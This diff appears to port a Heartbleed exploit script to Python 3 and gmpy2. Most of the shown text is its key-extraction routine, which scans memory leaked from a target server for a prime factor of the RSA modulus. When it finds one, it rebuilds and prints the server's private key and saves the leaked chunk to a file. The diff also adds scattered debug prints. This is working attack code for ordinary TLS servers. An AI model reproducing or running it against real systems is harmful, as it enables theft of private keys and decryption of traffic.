@@ -9,7 +9,7 @@
 
 import sys, struct, socket, time, select, re, os
 from optparse import OptionParser
-import pdb;
+import gmpy2
 
 
 options = OptionParser(
@@ -1055,24 +1055,27 @@ def bleed(targ, port):
 def extractkey(host, chunk, modulus):
 
     # print "\nChecking for private key...\n"
-
     n = int(modulus, 16)
 
-    keysize = n.bit_length() / 16
-
+    keysize = int(n.bit_length() / 16)
+    
+    #print(isinstance(chunk, int))
+  
     for offset in range(0, len(chunk) - keysize):
-
+        
         p = int(
             "".join(
                 [
-                    "%02x" % ord(chunk[x])
+                    "%02x" % chunk[x]
                     for x in range(offset + keysize - 1, offset - 1, -1)
                 ]
             ).strip(),
             16,
         )
-
-        if gmpy.is_prime(p) and p != n and n % p == 0:
+        
+        
+        print("test3")
+        if gmpy2.is_prime(p) and p != n and n % p == 0:
 
             if opts.verbose:
 
@@ -1084,19 +1087,20 @@ def extractkey(host, chunk, modulus):
 
             phi = (p - 1) * (q - 1)
 
-            d = gmpy.invert(e, phi)
+            d = gmpy2.invert(e, phi)
 
             dp = d % (p - 1)
 
             dq = d % (q - 1)
 
-            qinv = gmpy.invert(q, p)
+            qinv = gmpy2.invert(q, p)
 
             seq = Sequence()
 
             for x in [0, n, e, d, p, q, dp, dq, qinv]:
-
+                print(x)
                 seq.setComponentByPosition(len(seq), Integer(x))
+                print("succes")
 
             print(
                 "\n\n-----BEGIN RSA PRIVATE KEY-----\n%s-----END RSA PRIVATE KEY-----\n\n"
@@ -1108,7 +1112,7 @@ def extractkey(host, chunk, modulus):
             privkeydump.write(chunk)
 
             return True
-
+                
         else:
 
             return False
